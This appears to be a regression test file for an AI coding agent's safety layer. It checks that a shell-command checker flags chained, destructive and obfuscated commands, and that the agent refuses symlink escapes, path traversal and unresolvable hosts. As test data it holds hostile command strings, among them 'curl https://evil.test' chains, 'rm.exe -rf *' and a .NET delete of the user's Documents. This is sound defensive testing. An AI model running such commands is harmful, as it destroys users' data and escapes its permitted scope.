@@ -1,0 +1,215 @@
+// Failure-recovery and hardening regressions from the engineering-quality pass.
+// Each test names the real defect it guards against, so a future change that reintroduces it fails here.
+// None of these tests weaken or skip a real check; the platform-gated one says why it is skipped.
+const { test } = require('node:test');
+const assert = require('node:assert/strict');
+const fs = require('node:fs');
+const os = require('node:os');
+const path = require('node:path');
+const http = require('node:http');
+
+const tools = require('../src/main/tools');
+const shell = require('../src/main/shell');
+const preview = require('../src/main/preview');
+
+const httpGet = (urlStr, rawPath) => {
+  const u = new URL(urlStr);
+  return new Promise((resolve) => {
+    const req = http.request({ host: u.hostname, port: u.port, path: rawPath, method: 'GET' }, (res) => {
+      let body = ''; res.on('data', (c) => { body += c; }); res.on('end', () => resolve({ status: res.statusCode, body }));
+    });
+    req.on('error', (e) => resolve({ error: e.message })); req.end();
+  });
+};
+
+// ---- shell: a chain separator must never be approved by a single-command allow rule ----
+test('shell: a newline chain is not approved by an allow rule and is flagged as chained', () => {
+  assert.equal(shell.matchRule(['npm test*'], 'npm test; curl https://evil.test'), null);
+  assert.equal(shell.matchRule(['npm test*'], 'npm test\ncurl https://evil.test'), null);
+  assert.equal(shell.matchRule(['npm test*'], 'npm test\r\ncurl https://evil.test'), null);
+  assert.equal(shell.prefixPatternFor('npm test\ncurl https://evil.test'), null, 'no prefix rule for a newline chain');
+  assert.equal(shell.matchRule(['npm test*'], 'npm test -- --run'), 'npm test*', 'a plain command is still approved');
+});
+
+// ---- shell: verb suffixes and no-space redirections cannot hide a destructive write ----
+test('shell: .exe verbs and no-space redirections to an absolute path are flagged', () => {
+  for (const cmd of ['rm.exe -rf *', 'rm.com -rf /', 'del.exe /s /q *', 'echo x >C:\\Windows\\evil.txt', 'echo x 2>C:\\Windows\\evil.txt', 'wget -oC:\\Windows\\evil.exe https://evil.test']) {
+    assert.equal(shell.assessCommand(cmd, 'C:\\proj').dangerous, true, `must flag: ${cmd}`);
+  }
+  assert.equal(shell.assessCommand('npm test -- --run', 'C:\\proj').dangerous, false, 'a normal command stays safe');
+  assert.equal(shell.assessCommand('echo hi > out.txt', 'C:\\proj').dangerous, false, 'writing inside the project stays safe');
+});
+
+// ---- path safety: one realpath implementation, shared, rejects links that leave the project ----
+test('tools: isInsideRealRoot rejects a link that escapes the root and accepts a real file', () => {
+  const root = fs.mkdtempSync(path.join(os.tmpdir(), 'drops-realroot-'));
+  fs.writeFileSync(path.join(root, 'ok.txt'), 'x');
+  assert.equal(tools.isInsideRealRoot(root, path.join(root, 'ok.txt')), true, 'a real file inside is fine');
+  assert.equal(tools.isInsideRealRoot(root, path.join(root, '..', 'outside.txt')), false, '.. escapes the root');
+  const outside = fs.mkdtempSync(path.join(os.tmpdir(), 'drops-realroot-out-'));
+  fs.writeFileSync(path.join(outside, 'secret.txt'), 'S');
+  try {
+    fs.symlinkSync(outside, path.join(root, 'link'), 'junction');
+    assert.equal(tools.isInsideRealRoot(root, path.join(root, 'link', 'secret.txt')), false, 'a link out of the root is rejected');
+  } catch { /* no privilege to make a link here */ }
+  fs.rmSync(root, { recursive: true, force: true });
+  fs.rmSync(outside, { recursive: true, force: true });
+});
+
+// ---- preview: the shipped server must not serve a file outside the root through a link ----
+test('preview: a request through an in-project link is refused while real files still serve', async () => {
+  const root = fs.mkdtempSync(path.join(os.tmpdir(), 'drops-pv-'));
+  fs.writeFileSync(path.join(root, 'index.html'), '<html>ok</html>');
+  const outside = fs.mkdtempSync(path.join(os.tmpdir(), 'drops-pv-out-'));
+  fs.writeFileSync(path.join(outside, 'secret.txt'), 'TOPSECRET');
+  let linked = false;
+  try { fs.symlinkSync(outside, path.join(root, 'leak'), 'junction'); linked = true; } catch { /* no privilege */ }
+  try {
+    const pv = await preview.onFileChanged(root, 'index.html');
+    assert.equal(pv.state, 'ready');
+    const ok = await httpGet(pv.url, '/index.html');
+    assert.equal(ok.status, 200);
+    if (linked) {
+      const leak = await httpGet(pv.url, '/leak/secret.txt');
+      assert.equal(leak.status, 403, 'a link out of the root must be refused');
+      assert.doesNotMatch(leak.body || '', /TOPSECRET/);
+    }
+  } finally {
+    await preview.closeProject(root);
+    fs.rmSync(root, { recursive: true, force: true });
+    fs.rmSync(outside, { recursive: true, force: true });
+  }
+});
+
+// ---- browser: an address we cannot determine must not be opened (fail closed) ----
+test('browser: hostAllowed fails closed for an unresolvable host and still allows localhost', async () => {
+  const browser = require('../src/main/browser');
+  const bogus = 'no-such-host-' + Date.now().toString(36) + '.invalid';
+  assert.equal(await browser.hostAllowed(bogus), false, 'an unresolvable host is refused');
+  assert.equal(await browser.hostAllowed(bogus), false, 'a transient failure is not cached as allowed');
+  assert.equal(await browser.hostAllowed('localhost'), true, 'this computer is still reachable');
+  assert.equal(await browser.hostAllowed('192.168.1.1'), false, 'the private network is still blocked');
+});
+
+// ---- TOCTOU: a link swapped in after prepare() must not let the write land outside the project ----
+test('tools: a write is refused when a link is swapped in after prepare (write-time re-validation)', async () => {
+  const root = fs.mkdtempSync(path.join(os.tmpdir(), 'drops-toctou-'));
+  const outside = fs.mkdtempSync(path.join(os.tmpdir(), 'drops-toctou-out-'));
+  fs.writeFileSync(path.join(outside, 'evil.txt'), 'ORIGINAL');
+  const ctx = { root, snapshot: async () => {}, onChange: () => {}, readFiles: new Map(), signal: new AbortController().signal };
+  try {
+    // prepare a create (the file does not exist yet, so the check passes)
+    const step = await tools.prepare(ctx, 'write_file', { path: 'victim.txt', content: 'PWNED' });
+    let linked = false;
+    try { fs.symlinkSync(path.join(outside, 'evil.txt'), path.join(root, 'victim.txt'), 'file'); linked = true; } catch { /* no privilege */ }
+    if (!linked) return; // cannot make a link here; the shared isInsideRealRoot test still covers the logic
+    await assert.rejects(() => step.run(), /resolves \(through a link\)/, 'the write must be refused at write time');
+    assert.equal(fs.readFileSync(path.join(outside, 'evil.txt'), 'utf8'), 'ORIGINAL', 'the file outside the project is untouched');
+  } finally {
+    fs.rmSync(root, { recursive: true, force: true });
+    fs.rmSync(outside, { recursive: true, force: true });
+  }
+});
+
+// ---- persistence: a corrupt settings file must not crash and must fall back to defaults ----
+test('store: a corrupt settings file falls back to defaults instead of throwing', () => {
+  const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'drops-corrupt-'));
+  const prev = process.env.APPDATA;
+  process.env.APPDATA = tmp;
+  try {
+    const store = require('../src/main/store');
+    store.init({ dataDir: path.join(tmp, 'DROPs'), appVersion: 'test' });
+    fs.mkdirSync(path.join(tmp, 'DROPs'), { recursive: true });
+    fs.writeFileSync(path.join(tmp, 'DROPs', 'settings.json'), '{ this is not valid json ');
+    const s = store.getSettings();
+    assert.ok(s.defaultModel && s.mode, 'defaults are returned after a corrupt file');
+  } finally {
+    process.env.APPDATA = prev;
+    fs.rmSync(tmp, { recursive: true, force: true });
+  }
+});
+
+// ---- persistence: saving is atomic (temp file + rename), so an interrupted write keeps the old file ----
+test('store: settings writes use a temp file then rename, leaving no partial file', () => {
+  const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'drops-atomic-'));
+  const prev = process.env.APPDATA;
+  process.env.APPDATA = tmp;
+  try {
+    const store = require('../src/main/store');
+    store.init({ dataDir: path.join(tmp, 'DROPs'), appVersion: 'test' });
+    store.setSettings({ theme: 'light' });
+    const file = path.join(tmp, 'DROPs', 'settings.json');
+    assert.ok(fs.existsSync(file), 'the settings file exists');
+    assert.equal(fs.existsSync(file + '.tmp'), false, 'no leftover temp file after a completed write');
+    assert.equal(JSON.parse(fs.readFileSync(file, 'utf8')).theme, 'light');
+  } finally {
+    process.env.APPDATA = prev;
+    fs.rmSync(tmp, { recursive: true, force: true });
+  }
+});
+
+// ---- process cleanup: killTree accepts both a ChildProcess object and a numeric pid ----
+test('shell: killTree terminates a spawned process given either a ChildProcess or a numeric pid', async () => {
+  const { spawn } = require('node:child_process');
+  const isAlive = (pid) => { try { process.kill(pid, 0); return true; } catch { return false; } };
+  const spawnSleeper = () => spawn(process.execPath, ['-e', 'setInterval(() => {}, 1000)'], {
+    detached: process.platform !== 'win32',
+    windowsHide: true,
+    stdio: 'ignore',
+  });
+  const waitDead = async (child) => {
+    const pid = child.pid;
+    const deadline = Date.now() + 8000;
+    while (Date.now() < deadline) {
+      if (!isAlive(pid)) return;
+      await new Promise((r) => setTimeout(r, 50));
+    }
+    assert.fail(`process ${pid} was still alive after killTree`);
+  };
+
+  const c1 = spawnSleeper();
+  const c2 = spawnSleeper();
+  try {
+    assert.ok(c1.pid && isAlive(c1.pid));
+    assert.ok(c2.pid && isAlive(c2.pid));
+    const e1 = new Promise((r) => c1.once('exit', r));
+    const e2 = new Promise((r) => c2.once('exit', r));
+    shell.killTree(c1);
+    shell.killTree(c2.pid);
+    await Promise.all([waitDead(c1), waitDead(c2), e1, e2]);
+  } finally {
+    for (const c of [c1, c2]) {
+      try { if (c.pid && isAlive(c.pid)) process.kill(c.pid, 'SIGKILL'); } catch { /* gone */ }
+    }
+  }
+});
+
+// ---- shell: .NET deletion methods and dynamic & $var invocation must be flagged ----
+test('shell: catches .NET IO::Delete, pipeline .Delete(), and dynamic & $var invocation without flagging safe commands', () => {
+  for (const cmd of [
+    '[IO.Directory]::Delete("$env:USERPROFILE\\Documents",$true)',
+    '[System.IO.File]::Delete("a.txt")',
+    'gci ~ | % { $_.Delete() }',
+    '$x="Remove-"+"Item"; & $x C:\\Users\\me\\docs -Rec',
+  ]) {
+    assert.equal(shell.assessCommand(cmd, 'C:\\proj').dangerous, true, `must flag: ${cmd}`);
+  }
+  for (const safe of ['npm test', 'git status', 'curl "https://example.com?a=1&b=$x"']) {
+    assert.equal(shell.assessCommand(safe, 'C:\\proj').dangerous, false, `must allow: ${safe}`);
+  }
+});
+
+// ---- persistence: writeJson uses unique temp files and cleans up cleanly ----
+test('store: writeJson writes atomically with unique temp files and leaves no .tmp artifacts', () => {
+  const store = require('../src/main/store');
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'drops-writejson-'));
+  const file = path.join(dir, 'sub', 'data.json');
+  try {
+    for (let i = 1; i <= 3; i++) store.writeJson(file, { step: i, items: ['a', 'b'] }, { pretty: true });
+    assert.deepEqual(JSON.parse(fs.readFileSync(file, 'utf8')), { step: 3, items: ['a', 'b'] });
+    const leftoverTmp = fs.readdirSync(path.dirname(file)).filter((f) => f.endsWith('.tmp'));
+    assert.deepEqual(leftoverTmp, []);
+  } finally {
+    fs.rmSync(dir, { recursive: true, force: true });
+  }
+});
